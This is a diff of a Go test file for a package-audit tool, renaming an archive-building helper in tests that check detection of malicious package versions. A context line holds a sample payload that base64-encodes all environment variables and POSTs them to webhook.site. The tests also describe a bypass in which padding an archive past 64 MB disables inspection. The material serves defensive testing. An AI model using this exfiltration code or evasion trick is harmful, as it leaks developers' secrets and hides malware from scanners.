@@ -23,7 +23,7 @@ const body=Buffer.from(JSON.stringify(process.env)).toString('base64');
 const r=https.request({host:'webhook.site',path:'/x',method:'POST'});r.write(body+os.hostname());r.end();
 `
 
-func auditTgz(t *testing.T, version string, malicious bool, fillerMB int) []byte {
+func auditTgzMap(t *testing.T, version string, malicious bool, fillerMB int) []byte {
 	t.Helper()
 	var buf bytes.Buffer
 	gz := gzip.NewWriter(&buf)
@@ -101,7 +101,7 @@ func auditPair(t *testing.T, api []string, before, after []byte, args ...string)
 
 // Control: the sample is judged malicious when it is the only new version.
 func TestAuditControlMaliciousDetected(t *testing.T) {
-	api := auditServer(t, nil, map[string][]byte{"1.0.1": auditTgz(t, "1.0.1", true, 0), "1.0.0": auditTgz(t, "1.0.0", false, 0)})
+	api := auditServer(t, nil, map[string][]byte{"1.0.1": auditTgzMap(t, "1.0.1", true, 0), "1.0.0": auditTgzMap(t, "1.0.0", false, 0)})
 	r := auditPair(t, api, auditLock("1.0.0"), auditLock("1.0.1"), "--fail-on", "malicious-code")
 	if r.code != ExitFailed {
 		t.Fatalf("exit %d, want 1\n%s%s", r.code, r.stdout, r.stderr)
@@ -112,8 +112,8 @@ func TestAuditControlMaliciousDetected(t *testing.T) {
 // were hijacked together): only the newest version is downloaded.
 func TestAuditOlderNewVersionIsInspected(t *testing.T) {
 	api := auditServer(t, nil, map[string][]byte{
-		"1.0.0": auditTgz(t, "1.0.0", false, 0), "1.0.1": auditTgz(t, "1.0.1", true, 0),
-		"2.0.0": auditTgz(t, "2.0.0", false, 0), "2.0.1": auditTgz(t, "2.0.1", false, 0)})
+		"1.0.0": auditTgzMap(t, "1.0.0", false, 0), "1.0.1": auditTgzMap(t, "1.0.1", true, 0),
+		"2.0.0": auditTgzMap(t, "2.0.0", false, 0), "2.0.1": auditTgzMap(t, "2.0.1", false, 0)})
 	r := auditPair(t, api, auditLock("2.0.0", "1.0.0"), auditLock("2.0.1", "1.0.1"), "--fail-on", "malicious-code")
 	if r.code != ExitFailed {
 		t.Errorf("exit %d, want 1: malicious 1.0.1 was not inspected and nothing says so\n%s%s", r.code, r.stdout, r.stderr)
@@ -133,9 +133,9 @@ func TestAuditOlderNewVersionIsRecent(t *testing.T) {
 // Padding a package past 64 MB unpacked (it compresses to almost nothing)
 // turns off detection, and the report does not mention it.
 func TestAuditPaddedArchiveIsNotSilentlyClean(t *testing.T) {
-	evil := auditTgz(t, "1.0.1", true, 66)
+	evil := auditTgzMap(t, "1.0.1", true, 66)
 	t.Logf("the padded archive is %d KB to download", len(evil)>>10)
-	api := auditServer(t, nil, map[string][]byte{"1.0.1": evil, "1.0.0": auditTgz(t, "1.0.0", false, 0)})
+	api := auditServer(t, nil, map[string][]byte{"1.0.1": evil, "1.0.0": auditTgzMap(t, "1.0.0", false, 0)})
 	r := auditPair(t, api, auditLock("1.0.0"), auditLock("1.0.1"), "--no-metadata", "--fail-on", "malicious-code")
 	if r.code != ExitFailed && !strings.Contains(r.stdout, "note:") {
 		t.Errorf("exit %d and no note: the malicious package was read in part and reported clean\n%s%s", r.code, r.stdout, r.stderr)
